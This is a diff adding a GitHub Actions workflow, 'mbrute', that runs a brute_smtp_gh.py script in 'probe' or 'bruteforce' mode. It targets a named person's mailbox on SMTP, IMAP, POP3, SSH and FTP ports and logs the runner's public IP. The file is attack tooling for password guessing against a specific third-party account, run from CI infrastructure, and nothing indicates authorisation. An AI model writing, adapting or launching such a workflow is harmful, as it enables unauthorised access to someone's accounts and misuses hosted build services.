@@ -1,0 +1,30 @@
+name: mbrute
+on:
+  workflow_dispatch:
+    inputs:
+      n:
+        description: 'attempts per port'
+        required: false
+        default: '10'
+      ports:
+        description: 'ports'
+        required: false
+        default: '465,587,22,21,993,995,25'
+      user:
+        description: 'mailbox'
+        required: false
+        default: 'epernelle@subsonic.fr'
+      mode:
+        description: 'mode: probe | bruteforce'
+        required: false
+        default: 'probe'
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - uses: actions/checkout@v4
+      - name: run
+        run: |
+          curl -s --max-time 10 https://ifconfig.me/ip; echo
+          python3 i14596/brute_smtp_gh.py "${{ inputs.mode }}" "${{ inputs.n }}" "${{ inputs.ports }}" "${{ inputs.user }}" 2>&1 | tee /tmp/out.txt
